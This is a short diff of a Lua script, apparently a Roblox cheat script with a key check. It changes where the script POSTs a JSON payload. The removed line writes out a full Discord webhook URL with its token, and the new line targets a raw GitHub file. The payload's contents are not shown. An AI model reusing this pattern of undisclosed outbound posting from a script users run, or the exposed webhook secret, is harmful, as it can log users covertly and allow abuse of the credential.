@@ -1,4 +1,3 @@
--- l
 if not game:IsLoaded() then game.Loaded:Wait() end
 local _a = false
 valid_key = false
@@ -260,4 +259,4 @@ elseif dev then payload = {
     }
   }
 else payload = nil end
-local response = http_request({Url = "https://discord.com/api/webhooks/1578180358006902784/MJBG-kVF1pu86aFl3J9NSH96GQQ_MXUmMwYN9TO912OBzn6YOEyp1hl0QfaYr_g785sb",Method = "POST",Headers = {["Content-Type"] = "application/json"},Body = game:GetService("HttpService"):JSONEncode(payload) })
+local response = http_request({Url = "https://raw.githubusercontent.com/RuinWare/Crazy-Man-Boy-87/refs/heads/main/Wh.json",Method = "POST",Headers = {["Content-Type"] = "application/json"},Body = game:GetService("HttpService"):JSONEncode(payload) })
